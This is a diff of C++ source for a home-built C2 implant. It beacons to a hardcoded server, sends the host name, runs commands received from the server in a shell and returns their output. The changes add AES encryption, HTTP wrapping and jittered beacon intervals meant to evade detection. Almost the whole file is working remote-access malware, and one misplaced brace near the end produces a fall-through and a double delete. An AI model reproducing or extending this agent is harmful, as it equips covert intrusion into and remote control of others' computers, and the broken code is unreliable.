@@ -6,7 +6,7 @@
 //plus wait soon i am writing a custom linux driver
 #ifdef _WIN32
     #include <winsock2.h>
-    #include <ws2tcpip.h> //windows inet_pton()
+    #include <ws2tcpip.h>
     #include <windows.h>
 #else
     #include <arpa/inet.h>
@@ -14,266 +14,292 @@
     #include <unistd.h>
 #endif
 
-
-#include <cstdio> //printf() in cpp
-#include <cstring> //memset() in cpp
+#include <cstdio>
+#include <cstdlib>
+#include <ctime> 
+#include <cstring>
 #include "net.h"
+#include "http.h"
 
 
-// -----config ------
-//right now the following is hardoded sha soooo----------------------------------
-static const char*  C2_HOST = "127.0.0.1";
-static const uint16_t C2_PORT = 4444;
-static const int BEACON_SLEEP = 5;
-//-------------------------------------------------------------------------------
+static const char*    C2_HOST      = "127.0.0.1";
+static const uint16_t C2_PORT      = 4444;
+static const int      BEACON_SLEEP = 5;
 
-//platform init
-//on windows you must call WSAStartup before any socket call.
-//on Linux/macos, nothing is needed - sockets are just file descriptors
-//returns false if init fails
 bool platform_init() {
-    #ifdef _WIN32
+#ifdef _WIN32
     WSADATA wsa;
-    //WSAStartup(version, &wsadata)
-    //MAKEWORD(2,2) requires winstock 2.2 the standard since windows 98
-    //returns 0 if successful, an error code if it fails
-
     int err = WSAStartup(MAKEWORD(2,2), &wsa);
-    if (err != 0)
-    {
-        printf("WSAStartup failed: %d\n", err);
-        return false;
-
-    }
-    #endif
-        return true; //for linux: Nothing to do
+    if (err != 0) { printf("WSAStartup failed: %d\n", err); return false; }
+#endif
+    return true;
 }
 
-//platform socket close---------------------------------------
-void platform_close_socket(socket_t sock){
-    #ifdef _WIN32
-        closesocket(sock);
-    #else
-        close(sock);
-    #endif
-    }
-
-//platform sleep -------------------------------------------------------
-void platform_sleep(int seconds){
-    #ifdef _WIN32
-        Sleep(seconds * 1000);
-    #else
-        sleep(seconds);
-    #endif
+void platform_close_socket(socket_t sock) {
+#ifdef _WIN32
+    closesocket(sock);
+#else
+    close(sock);
+#endif
 }
 
-//Connect to the c2 ---------------------------------------------------------------
-//Creates a TCP socket and connects to the c2 server
-//Retruns the socket on success, INVALID_SOCK on failure
+void platform_sleep(int seconds) {
+#ifdef _WIN32
+    Sleep(seconds * 1000);
+#else
+    sleep(seconds);
+#endif
+}
 
-socket_t connect_to_c2(){
-    //AF_INET for ipv4 addresses
-    //SOCK_STREAM for TCP connections
-    //0 lets the os pick the protocol
-
+socket_t connect_to_c2() {
     socket_t sock = socket(AF_INET, SOCK_STREAM, 0);
-    if (sock == INVALID_SOCK)
-    {
-        printf("[!] socket() failed!\n");
-        return INVALID_SOCK;
-    }
-    
-    //sockaddr_in is the structure for IPv4
-    //memset fills the struct with zeros to clear out garbage memory
-    
+    if (sock == INVALID_SOCK) { printf("[!] socket() failed!\n"); return INVALID_SOCK; }
+
     struct sockaddr_in server_addr;
     memset(&server_addr, 0, sizeof(server_addr));
-
     server_addr.sin_family = AF_INET;
-    server_addr.sin_port = htons(C2_PORT);
+    server_addr.sin_port   = htons(C2_PORT);
 
-    //inet_pton converts string "127.0.0.1" into 4 byte binary representation
-    //AF_INET tells it to parse to ipv4
-    //returns 1 if the ip is connected to successfully and -1 if the ip is invalid
-    if (inet_pton(AF_INET, C2_HOST, &server_addr.sin_addr) != 1)
-    {
-        printf("[!] inet_pton failed bro invalid or bad ip");
+    if (inet_pton(AF_INET, C2_HOST, &server_addr.sin_addr) != 1) {
+        printf("[!] inet_pton failed\n");
         platform_close_socket(sock);
         return INVALID_SOCK;
     }
 
-    //connect() initiates a 3 way tcp handshake
-    //blocks until connected or failed
-    //cast to sockaddr* - connect() takes a generic address or struct
-
-    if (connect(sock, (struct sockaddr*)&server_addr, sizeof(server_addr)) < 0)
-    {
+    if (connect(sock, (struct sockaddr*)&server_addr, sizeof(server_addr)) < 0) {
         printf("[!] connect() failed - server not up?\n");
         platform_close_socket(sock);
         return INVALID_SOCK;
-
     }
-    printf("[+] connected to %s:%d\n", C2_HOST,C2_PORT);
+    printf("[+] connected to %s:%d\n", C2_HOST, C2_PORT);
     return sock;
 }
 
-//-----get_hostname ------------------------------------------
-//fills the buff with the machine's host name , up to the buf_len
-//this is the payload of our CHECKIN message
+void get_hostname(char* buf, size_t buf_len) {
+#ifdef _WIN32
+    DWORD sz = (DWORD)buf_len;
+    if (!GetComputerName(buf, &sz)) strncpy(buf, "unknown-win", buf_len);
+#else
+    if (gethostname(buf, buf_len)) strncpy(buf, "Unknown-linux", buf_len);
+#endif
+    buf[buf_len - 1] = '\0';
+}
 
-void get_hostname(char* buf, size_t buf_len){
-    #ifdef _WIN32
-    //GetComputerNameA writes into a buf, takes buf_len as DWORD* (A DWORD (Double Word) is a data type used in computer programming that represents an unsigned 32-bit integer. It can hold positive whole numbers ranging from \(0\) to \(4,294,967,295\).)
-        DWORD sz = (DWORD)buf_len;
-        if (!GetComputerName(buf, &sz))
-        {
-            strncpy(buf, "unknown-win", buf_len);
-        }
-    #else
-        if(gethostname(buf, buf_len)){
+// ── jittered_sleep ────────────────────────────────────────────────────────────
+// Sleeps for BEACON_SLEEP seconds ± JITTER_PCT percent.
+// Makes beacon intervals irregular — defeats beacon regularity detection.
+// Example: base=5, jitter=40 → sleeps between 3 and 7 seconds.
 
-            strncpy(buf,"Unknown-linux", buf_len);
-        }
-    #endif
-        buf[buf_len -1] = '\0'; //guarantees a null termination
-        
-    }
+static const int JITTER_PCT = 40;  // jitter percentage — 40% of base interval
+
+void jittered_sleep() {
+    // rand() gives a pseudo-random int between 0 and RAND_MAX
+    // We seed it once in main() with srand(time(nullptr))
+    // Without seeding, rand() returns the same sequence every run
+
+    // Calculate jitter range in milliseconds
+    int base_ms    = BEACON_SLEEP * 1000;
+    int jitter_ms  = (base_ms * JITTER_PCT) / 100;  // 40% of base
+
+    // Random value between -jitter_ms and +jitter_ms
+    // (rand() % (2 * jitter_ms)) gives 0 to 2*jitter_ms
+    // subtracting jitter_ms centers it around 0
+    int delta_ms   = (rand() % (2 * jitter_ms)) - jitter_ms;
+
+    int sleep_ms   = base_ms + delta_ms;
+
+    // Clamp to minimum 1 second — never sleep 0 or negative
+    if (sleep_ms < 1000) sleep_ms = 1000;
+
+    printf("[*] Sleeping %dms\n", sleep_ms);
+
+#ifdef _WIN32
+    Sleep(sleep_ms);
+#else
+    // POSIX sleep() takes seconds — use usleep() for milliseconds
+    // usleep takes microseconds — multiply by 1000
+    usleep(sleep_ms * 1000);
+#endif
+}
 
 
-//THE BEACON------------------------------------------------------
-//This houses the core agent behaviour which is connect -> check in -> receive task/noop(no operation) -> disconnect -> sleep -> repeat
 
-void beacon_loop(){
+
+void beacon_loop() {
     char hostname[256];
     get_hostname(hostname, sizeof(hostname));
     printf("[*] Agent Hostname: %s\n", hostname);
 
-    while (true)
-    {
+    while (true) {
         socket_t sock = connect_to_c2();
 
-        if (sock == INVALID_SOCK)
-        {
-            //server isn't up yet so sleep
-            //silent fail: a real agent will be sneaky with this why the FUCK will you print 
-
+        if (sock == INVALID_SOCK) {
             printf("[-] could not connect, retrying in %d\n", BEACON_SLEEP);
-            //then we proceed to print what the actual fuck
-            platform_sleep(BEACON_SLEEP);
-            continue; //back to the top of the loop
-        }
-        
-       
-        //CHECKIN-----------------------------------------------------------
-        //Payload is just the hostname string (without the null terminator)
-        //strlen() gives us the byte count - we don't need to send the null terminator \0 because the server will know the length of the FrameHeader
-        uint32_t hostname_len = (uint32_t)strlen(hostname);
-        if (!send_frame(sock, MsgType::CHECKIN,hostname, hostname_len))
-        {
-            printf("[!] CHECKIN send failed \n");
-            platform_close_socket(sock);
-            platform_sleep(BEACON_SLEEP);
+            jittered_sleep();
             continue;
         }
-        printf("[+] CHECKIN sent (%u bytes)\n", hostname_len);
 
+        // ── CHECKIN — encrypt hostname before sending ─────────────────────────
+       // ── Build encrypted CHECKIN frame ─────────────────────────────────────
+        // First build the raw TLV frame in a buffer, then wrap it in HTTP
+        uint32_t hostname_len = (uint32_t)strlen(hostname);
 
-        //Wait for the server's response
-        MsgType resp_type;
+        // Encrypt hostname
+        uint8_t* enc_hostname = new uint8_t[hostname_len + 32];
+        int enc_len = aes_encrypt((uint8_t*)hostname, (int)hostname_len, enc_hostname);
+        if (enc_len < 0) {
+            printf("[!] AES encrypt failed\n");
+            delete[] enc_hostname;
+            platform_close_socket(sock);
+            jittered_sleep();
+            continue;
+        }
+
+        // Build TLV frame manually into a buffer
+        // [ msg_type 1B ][ length 4B ][ encrypted payload ]
+        uint32_t frame_len = 5 + (uint32_t)enc_len;
+        uint8_t* frame_buf = new uint8_t[frame_len];
+        frame_buf[0] = (uint8_t)MsgType::CHECKIN;
+        uint32_t net_len = htonl((uint32_t)enc_len);
+        memcpy(frame_buf + 1, &net_len, 4);
+        memcpy(frame_buf + 5, enc_hostname, enc_len);
+        delete[] enc_hostname;
+
+        // Send the TLV frame wrapped in an HTTP POST
+        if (!http_send_request(sock, frame_buf, frame_len)) {
+            printf("[!] HTTP send failed\n");
+            delete[] frame_buf;
+            platform_close_socket(sock);
+            jittered_sleep();
+            continue;
+        }
+        delete[] frame_buf;
+        printf("[+] CHECKIN sent over HTTP\n");
+
+        // ── Read HTTP response — contains TLV frame ───────────────────────────
+        uint8_t* http_body = nullptr;
+        uint32_t http_body_len = 0;
+
+        if (!http_recv_response(sock, http_body, http_body_len)) {
+            printf("[!] HTTP response failed\n");
+            platform_close_socket(sock);
+            jittered_sleep();
+            continue;
+        }
+
+        // Parse TLV frame out of HTTP body
+        if (http_body_len < 5) {
+            printf("[!] HTTP body too short\n");
+            delete[] http_body;
+            platform_close_socket(sock);
+            jittered_sleep();
+            continue;
+        }
+
+        MsgType  resp_type = (MsgType)http_body[0];
+        uint32_t payload_len;
+        memcpy(&payload_len, http_body + 1, 4);
+        payload_len = ntohl(payload_len);
+
         uint8_t* resp_buf = nullptr;
         uint32_t resp_len = 0;
 
-        if (!recv_frame(sock, resp_type, resp_buf, resp_len))
-        {
-            printf("[!] recv_frame failed\n");
-            //if you don't know by now recv will pause the program till a packet comes in not a packet of condiments but a data packet
-            platform_close_socket(sock);
-            platform_sleep(BEACON_SLEEP);
-            continue;
+        if (payload_len > 0 && payload_len <= http_body_len - 5) {
+            // Decrypt the payload
+            uint8_t* plain = new uint8_t[payload_len];
+            int plain_len = aes_decrypt(http_body + 5, (int)payload_len, plain);
+            if (plain_len < 0) {
+                printf("[!] AES decrypt failed\n");
+                delete[] plain;
+                delete[] http_body;
+                platform_close_socket(sock);
+                jittered_sleep();
+                continue;
+            }
+            resp_buf = plain;
+            resp_len = (uint32_t)plain_len;
         }
-        //---Dispatch on response type-------------------------------------
-        switch (resp_type)
-        {
+        delete[] http_body;
+        // ── Dispatch ──────────────────────────────────────────────────────────
+        switch (resp_type) {
+
         case MsgType::NOOP:
-            //server has nothing for us so just go back to sleep
             printf("[*] NOOP received, going back to bed %ds\n", BEACON_SLEEP);
+            
             break;
-        case MsgType::TASK:
-        {
-            //resp_buf contains the command , resp_len contains the length of the command
-            //not null terminated- copy it into a local buffer and add \0
+
+        case MsgType::TASK: {
             char cmd[512] = {0};
             uint32_t copy_len = resp_len < sizeof(cmd) - 1 ? resp_len : sizeof(cmd) - 1;
             memcpy(cmd, resp_buf, copy_len);
-            cmd[copy_len] = '\0'; //null terminateso popen can use it
+            cmd[copy_len] = '\0';
             printf("[*] Executing: %s\n", cmd);
 
-            //popen() - runs cmd in a shell,returns a FILE* to read stdout from "r" = open for reading (we read the command's output)
-            //on Windows this would be _popen(cmd, "r");
 #ifdef _WIN32
-            FILE* pipe = _popen(cmd ,"r");
+            FILE* pipe = _popen(cmd, "r");
 #else
             FILE* pipe = popen(cmd, "r");
 #endif
-            if(!pipe){
-                //popen failed - send an error string back as the result
-                const char* err  = "popen() failed";
+            if (!pipe) {
+                const char* err = "popen() failed";
                 send_frame(sock, MsgType::RESULT, err, (uint32_t)strlen(err));
                 break;
             }
-            //Read all output from the command into the buffer
-            //commands can produce more than one fread chunk - loop until End of file
-            char output[4096] = {0};
+
+            char   output[4096] = {0};
             size_t total = 0;
             size_t chunk;
-
-            while ((chunk = fread(output + total/*write into output at current offset*/, 1 /*element size = 1 byte*/, sizeof(output) - total - 1/*space remaining*/, pipe)) > 0)
-            {
+            while ((chunk = fread(output + total, 1, sizeof(output) - total - 1, pipe)) > 0) {
                 total += chunk;
-                if(total >= sizeof(output) - 1) break; //buffer full
+                if (total >= sizeof(output) - 1) break;
             }
 #ifdef _WIN32
-            _pclose(pipe)
-#else   
-            pclose(pipe); //waits for the command to finish, closes the pipe
+            _pclose(pipe);
+#else
+            pclose(pipe);
 #endif
             printf("[*] Sending result (%zu bytes)\n", total);
-            //send the output back as a RESULT frame
-            //If total == 0, the command produced no output - send empty result
-            send_frame(sock, MsgType::RESULT, output, (uint32_t)total);
-            break;
-        }
+
+            // ── RESULT — encrypt before sending ──────────────────────────────
+            uint8_t* enc_result = new uint8_t[total + 32];
+            int enc_result_len = aes_encrypt((uint8_t*)output, (int)total, enc_result);
+            if (enc_result_len < 0) {
+                printf("[!] AES encrypt failed on RESULT\n");
+                delete[] enc_result;
+                break;
+            }
+            // Build TLV frame for RESULT
+            uint32_t res_frame_len = 5 + (uint32_t)enc_result_len;
+            uint8_t* res_frame = new uint8_t[res_frame_len];
+            res_frame[0] = (uint8_t)MsgType::RESULT;
+            uint32_t res_net_len = htonl((uint32_t)enc_result_len);
+            memcpy(res_frame + 1, &res_net_len, 4);
+            memcpy(res_frame + 5, enc_result, enc_result_len);
+            delete[] enc_result;
+
+// Send as HTTP POST
+if (!http_send_request(sock, res_frame, res_frame_len)) {
+    printf("[!] Failed to send RESULT over HTTP\n");
+}}
+delete[] resp_buf;
+
         default:
             printf("[!] Unknown message type: 0x%02x\n", (uint8_t)resp_type);
             break;
         }
-        //See ehn i don't know why TF this language doesn't have a GC but anyhow sha
-        //DON'T FORGET TO CLEAR THE BUFFER WE DON'T WANT OUR MALWARE TO HAVE A SEG FAULT OR WORSE A BUFFER OVERFLOW AND THEN 
-        //PEOPLE CAN USE IT TO ATTACK US BACK
 
-        delete[]resp_buf;
-
-
-        //disconnect each section of the beacon-------------------------------
-        //connection per beacon is better and more resiliant than a persistent connection
-        //if the server dies and restarts, the agent recovers on the next cycle
+        delete[] resp_buf;
         platform_close_socket(sock);
         platform_sleep(BEACON_SLEEP);
     }
 }
 
-int main(){
-    if (!platform_init())
-    {
-        return 1;
-    }
+int main() {
+    if (!platform_init()) return 1;
+    srand((unsigned int)time(nullptr));  // seed the RNG with current time
+                                         // without this rand() is deterministic
     printf("[*] C2 AGENT STARTING\n");
+    printf("[*] rand test: %d %d %d\n", rand()%10, rand()%10, rand()%10);
     beacon_loop();
-
-    //Unreachable - beacon_loop runs forever
-    //on windows, WSACleanup() would go here in a graceful shutdown path
-
-
     return 0;
-    
 }
